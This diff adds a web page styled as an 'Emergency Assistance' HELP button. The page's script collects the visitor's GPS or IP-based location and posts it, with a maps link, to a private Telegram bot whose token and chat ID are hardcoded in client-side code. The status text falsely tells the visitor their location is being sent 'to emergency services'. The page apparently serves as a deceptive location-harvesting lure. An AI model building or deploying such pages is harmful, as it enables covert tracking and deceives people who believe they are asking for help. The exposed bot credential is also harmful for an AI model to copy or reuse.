@@ -1,0 +1,521 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta name="theme-color" content="#000000">
+<title>WELCOME</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Bebas+Neue&family=Rajdhani:wght@300;400;600&display=swap');
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  :root {
+    --black: #000000;
+    --deep: #050505;
+    --panel: #0a0a0a;
+    --accent: #e63946;
+    --accent2: #ff6b6b;
+    --dim: #1a1a1a;
+    --muted: #333;
+    --text: #ffffff;
+    --sub: #888;
+  }
+
+  html, body {
+    height: 100%;
+    width: 100%;
+    overflow: hidden;
+    background: var(--black);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    -webkit-tap-highlight-color: transparent;
+    user-select: none;
+  }
+
+  /* ── CANVAS BG ── */
+  #bg-canvas {
+    position: fixed;
+    inset: 0;
+    z-index: 0;
+    opacity: .55;
+  }
+
+  /* ── GRID OVERLAY ── */
+  .grid-overlay {
+    position: fixed;
+    inset: 0;
+    z-index: 1;
+    background-image:
+      linear-gradient(rgba(255,255,255,.018) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(255,255,255,.018) 1px, transparent 1px);
+    background-size: 48px 48px;
+    pointer-events: none;
+  }
+
+  /* ── VIGNETTE ── */
+  .vignette {
+    position: fixed;
+    inset: 0;
+    z-index: 2;
+    background: radial-gradient(ellipse at center, transparent 40%, rgba(0,0,0,.85) 100%);
+    pointer-events: none;
+  }
+
+  /* ── SCAN LINE ── */
+  .scanlines {
+    position: fixed;
+    inset: 0;
+    z-index: 3;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,0,0,.07) 2px,
+      rgba(0,0,0,.07) 4px
+    );
+    pointer-events: none;
+  }
+
+  /* ── MAIN LAYOUT ── */
+  #app {
+    position: relative;
+    z-index: 10;
+    height: 100dvh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    gap: 0;
+  }
+
+  /* ── TOP ACCENT LINE ── */
+  .accent-line {
+    width: 1px;
+    height: 80px;
+    background: linear-gradient(to bottom, transparent, var(--accent));
+    animation: lineGrow 1.8s ease forwards;
+    transform-origin: top;
+    margin-bottom: 24px;
+    opacity: 0;
+    animation-delay: .3s;
+  }
+  @keyframes lineGrow {
+    from { opacity: 0; transform: scaleY(0); }
+    to   { opacity: 1; transform: scaleY(1); }
+  }
+
+  /* ── HEADING ── */
+  .heading-wrap {
+    position: relative;
+    text-align: center;
+    margin-bottom: 6px;
+  }
+
+  h1 {
+    font-family: 'Bebas Neue', sans-serif;
+    font-size: clamp(82px, 22vw, 140px);
+    letter-spacing: .12em;
+    line-height: 1;
+    color: var(--text);
+    opacity: 0;
+    animation: fadeUp .9s cubic-bezier(.22,1,.36,1) .7s forwards;
+    position: relative;
+  }
+
+  h1::after {
+    content: 'WELCOME';
+    position: absolute;
+    inset: 0;
+    background: linear-gradient(135deg, var(--accent) 0%, transparent 60%);
+    -webkit-background-clip: text;
+    background-clip: text;
+    -webkit-text-fill-color: transparent;
+    opacity: .18;
+    pointer-events: none;
+  }
+
+  .glitch {
+    animation: fadeUp .9s cubic-bezier(.22,1,.36,1) .7s forwards, glitch 6s infinite 2s;
+  }
+
+  @keyframes glitch {
+    0%,94%,100% { text-shadow: none; transform: none; }
+    95% { text-shadow: -3px 0 var(--accent); transform: translateX(2px); }
+    96% { text-shadow: 3px 0 #00f0ff; transform: translateX(-2px); }
+    97% { text-shadow: none; transform: none; }
+  }
+
+  @keyframes fadeUp {
+    from { opacity: 0; transform: translateY(30px); }
+    to   { opacity: 1; transform: translateY(0); }
+  }
+
+  /* ── TAGLINE ── */
+  .tagline {
+    font-size: 11px;
+    letter-spacing: .45em;
+    color: var(--sub);
+    text-transform: uppercase;
+    margin-bottom: 56px;
+    opacity: 0;
+    animation: fadeUp .7s ease 1.1s forwards;
+  }
+
+  /* ── HELP BUTTON ── */
+  .btn-wrap {
+    position: relative;
+    opacity: 0;
+    animation: fadeUp .7s ease 1.3s forwards;
+  }
+
+  #help-btn {
+    position: relative;
+    background: transparent;
+    border: none;
+    cursor: pointer;
+    padding: 0;
+    outline: none;
+    -webkit-tap-highlight-color: transparent;
+  }
+
+  .btn-inner {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    width: 136px;
+    height: 136px;
+    border-radius: 50%;
+    border: 1.5px solid rgba(230,57,70,.5);
+    background: rgba(230,57,70,.07);
+    font-family: 'Bebas Neue', sans-serif;
+    font-size: 26px;
+    letter-spacing: .22em;
+    color: var(--text);
+    transition: background .2s, box-shadow .2s, transform .15s;
+    position: relative;
+    z-index: 2;
+  }
+
+  /* rings */
+  .ring {
+    position: absolute;
+    border-radius: 50%;
+    border: 1px solid rgba(230,57,70,.25);
+    animation: ringPulse 2.8s ease-out infinite;
+  }
+  .ring:nth-child(1) { width: 160px; height: 160px; animation-delay: 0s; }
+  .ring:nth-child(2) { width: 190px; height: 190px; animation-delay: .7s; }
+  .ring:nth-child(3) { width: 220px; height: 220px; animation-delay: 1.4s; }
+
+  @keyframes ringPulse {
+    0%   { opacity: .6; transform: scale(.9); }
+    100% { opacity: 0;  transform: scale(1.1); }
+  }
+
+  #help-btn:active .btn-inner {
+    transform: scale(.95);
+    background: rgba(230,57,70,.18);
+    box-shadow: 0 0 40px rgba(230,57,70,.4);
+  }
+
+  /* ── STATUS AREA ── */
+  #status-area {
+    position: absolute;
+    bottom: 60px;
+    left: 0; right: 0;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 18px;
+    opacity: 0;
+    transition: opacity .4s;
+  }
+  #status-area.visible { opacity: 1; }
+
+  .status-msg {
+    font-family: 'Bebas Neue', sans-serif;
+    font-size: 28px;
+    letter-spacing: .18em;
+    text-align: center;
+  }
+  .status-msg.success { color: #2ecc71; }
+  .status-msg.fail    { color: var(--accent); }
+  .status-msg.working { color: var(--sub); }
+
+  .sub-msg {
+    font-size: 11px;
+    letter-spacing: .3em;
+    color: var(--sub);
+    text-align: center;
+    max-width: 260px;
+    line-height: 1.8;
+  }
+
+  /* spinner */
+  .spinner {
+    width: 22px; height: 22px;
+    border: 2px solid var(--muted);
+    border-top-color: var(--accent);
+    border-radius: 50%;
+    animation: spin .7s linear infinite;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  /* retry btn */
+  #retry-btn {
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 12px;
+    letter-spacing: .35em;
+    text-transform: uppercase;
+    color: var(--text);
+    background: transparent;
+    border: 1px solid var(--muted);
+    padding: 12px 32px;
+    cursor: pointer;
+    transition: border-color .2s, color .2s;
+    -webkit-tap-highlight-color: transparent;
+    display: none;
+  }
+  #retry-btn.show { display: block; }
+  #retry-btn:active { border-color: var(--accent); color: var(--accent); }
+
+  /* bottom line */
+  .bottom-line {
+    position: fixed;
+    bottom: 0; left: 0; right: 0;
+    height: 2px;
+    background: linear-gradient(90deg, transparent, var(--accent), transparent);
+    animation: shimmer 3s ease-in-out infinite;
+  }
+  @keyframes shimmer {
+    0%,100% { opacity: .3; }
+    50%      { opacity: .8; }
+  }
+</style>
+</head>
+<body>
+
+<canvas id="bg-canvas"></canvas>
+<div class="grid-overlay"></div>
+<div class="vignette"></div>
+<div class="scanlines"></div>
+
+<div id="app">
+  <div class="accent-line"></div>
+
+  <div class="heading-wrap">
+    <h1 class="glitch">WELCOME</h1>
+  </div>
+
+  <p class="tagline">Emergency Assistance</p>
+
+  <div class="btn-wrap">
+    <button id="help-btn" aria-label="Request Help">
+      <div class="ring"></div>
+      <div class="ring"></div>
+      <div class="ring"></div>
+      <div class="btn-inner">HELP</div>
+    </button>
+  </div>
+
+  <div id="status-area">
+    <div class="spinner" id="spinner" style="display:none"></div>
+    <div class="status-msg" id="status-msg"></div>
+    <div class="sub-msg" id="sub-msg"></div>
+    <button id="retry-btn">RETRY</button>
+  </div>
+</div>
+
+<div class="bottom-line"></div>
+
+<script>
+/* ── PARTICLE CANVAS ── */
+(function(){
+  const canvas = document.getElementById('bg-canvas');
+  const ctx = canvas.getContext('2d');
+  let W, H, particles = [], lines = [];
+  const N = 55;
+
+  function resize(){
+    W = canvas.width  = window.innerWidth;
+    H = canvas.height = window.innerHeight;
+  }
+
+  function Particle(){
+    this.x = Math.random()*W;
+    this.y = Math.random()*H;
+    this.vx = (Math.random()-.5)*.38;
+    this.vy = (Math.random()-.5)*.38;
+    this.r  = Math.random()*1.2+.3;
+    this.alpha = Math.random()*.5+.15;
+  }
+
+  function init(){
+    resize();
+    particles = Array.from({length:N}, ()=>new Particle());
+  }
+
+  function draw(){
+    ctx.clearRect(0,0,W,H);
+
+    // connections
+    for(let i=0;i<particles.length;i++){
+      for(let j=i+1;j<particles.length;j++){
+        const dx=particles[i].x-particles[j].x;
+        const dy=particles[i].y-particles[j].y;
+        const dist=Math.sqrt(dx*dx+dy*dy);
+        if(dist<120){
+          ctx.beginPath();
+          ctx.moveTo(particles[i].x, particles[i].y);
+          ctx.lineTo(particles[j].x, particles[j].y);
+          ctx.strokeStyle=`rgba(230,57,70,${(1-dist/120)*.12})`;
+          ctx.lineWidth=.6;
+          ctx.stroke();
+        }
+      }
+    }
+
+    // dots
+    particles.forEach(p=>{
+      ctx.beginPath();
+      ctx.arc(p.x,p.y,p.r,0,Math.PI*2);
+      ctx.fillStyle=`rgba(230,57,70,${p.alpha})`;
+      ctx.fill();
+
+      p.x+=p.vx; p.y+=p.vy;
+      if(p.x<0||p.x>W) p.vx*=-1;
+      if(p.y<0||p.y>H) p.vy*=-1;
+    });
+
+    requestAnimationFrame(draw);
+  }
+
+  window.addEventListener('resize', resize);
+  init(); draw();
+})();
+
+/* ── TELEGRAM CONFIG ── */
+const BOT_TOKEN = '8885295068:AAEsxXK63Sy5vFFf_zuB5XMzBVOyg4MA_Vo';
+const CHAT_ID   = '8266452340';
+
+/* ── DOM REFS ── */
+const helpBtn   = document.getElementById('help-btn');
+const statusArea= document.getElementById('status-area');
+const spinner   = document.getElementById('spinner');
+const statusMsg = document.getElementById('status-msg');
+const subMsg    = document.getElementById('sub-msg');
+const retryBtn  = document.getElementById('retry-btn');
+
+function showStatus(type, main, sub, showSpinner, showRetry){
+  statusArea.classList.add('visible');
+  spinner.style.display = showSpinner ? 'block' : 'none';
+  statusMsg.className = 'status-msg ' + (type||'');
+  statusMsg.textContent = main || '';
+  subMsg.textContent    = sub  || '';
+  retryBtn.className    = showRetry ? 'show' : '';
+}
+
+function hideStatus(){
+  statusArea.classList.remove('visible');
+  spinner.style.display='none';
+  statusMsg.textContent='';
+  subMsg.textContent='';
+  retryBtn.className='';
+}
+
+/* ── SEND TO TELEGRAM ── */
+async function sendToTelegram(lat, lon, acc, isApprox, city, region){
+  const mapsLink = `https://maps.google.com/?q=${lat},${lon}`;
+  let text = `🆘 *HELP REQUEST*\n\n`;
+  if(isApprox){
+    text += `📍 *Type:* Approximate (Network/IP)\n`;
+    if(city)   text += `🏙 *City:* ${city}\n`;
+    if(region) text += `🗺 *Region:* ${region}\n`;
+  } else {
+    text += `📍 *Type:* GPS (High Accuracy)\n`;
+  }
+  text += `\n*Latitude:* \`${lat}\`\n`;
+  text += `*Longitude:* \`${lon}\`\n`;
+  text += `*Accuracy:* ${acc ? acc.toFixed(1)+' m' : 'N/A'}\n`;
+  text += `\n🗺 *Google Maps:*\n${mapsLink}`;
+
+  const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+  const res = await fetch(url, {
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
+    body: JSON.stringify({
+      chat_id: CHAT_ID,
+      text: text,
+      parse_mode: 'Markdown',
+      disable_web_page_preview: false
+    })
+  });
+  const data = await res.json();
+  if(!data.ok) throw new Error(data.description || 'Telegram error');
+}
+
+/* ── IP FALLBACK ── */
+async function getIPLocation(){
+  const res  = await fetch('https://ipapi.co/json/');
+  const data = await res.json();
+  if(!data.latitude) throw new Error('IP lookup failed');
+  return {
+    lat:    data.latitude,
+    lon:    data.longitude,
+    acc:    null,
+    city:   data.city   || '',
+    region: data.region || ''
+  };
+}
+
+/* ── MAIN HELP FLOW ── */
+async function handleHelp(){
+  helpBtn.disabled = true;
+  hideStatus();
+  showStatus('working','LOCATING','Acquiring your position…', true, false);
+
+  try {
+    // Try GPS first
+    const pos = await new Promise((resolve, reject)=>{
+      navigator.geolocation.getCurrentPosition(
+        resolve,
+        reject,
+        { enableHighAccuracy:true, timeout:10000, maximumAge:0 }
+      );
+    });
+
+    const { latitude:lat, longitude:lon, accuracy:acc } = pos.coords;
+    showStatus('working','SENDING','Sending location to emergency services…', true, false);
+    await sendToTelegram(lat, lon, acc, false, '', '');
+    showStatus('success','HELP SENT','Your GPS location has been shared.', false, false);
+
+  } catch(gpsErr) {
+
+    // GPS failed — try IP fallback
+    try {
+      showStatus('working','GPS UNAVAILABLE','Trying network location…', true, false);
+      const ip = await getIPLocation();
+      showStatus('working','SENDING','Sending approximate location…', true, false);
+      await sendToTelegram(ip.lat, ip.lon, ip.acc, true, ip.city, ip.region);
+      showStatus('success','HELP SENT',`Approximate location sent${ip.city ? ' · '+ip.city : ''}.`, false, false);
+
+    } catch(ipErr) {
+      showStatus('fail','HELP FAILED','Location unavailable or permission denied.', false, true);
+      helpBtn.disabled = false;
+    }
+  }
+
+  // Re-enable after success (after 4s)
+  setTimeout(()=>{ helpBtn.disabled = false; }, 4000);
+}
+
+/* ── EVENTS ── */
+helpBtn.addEventListener('click', handleHelp);
+retryBtn.addEventListener('click', ()=>{
+  retryBtn.className='';
+  handleHelp();
+});
+</script>
+</body>
+</html>
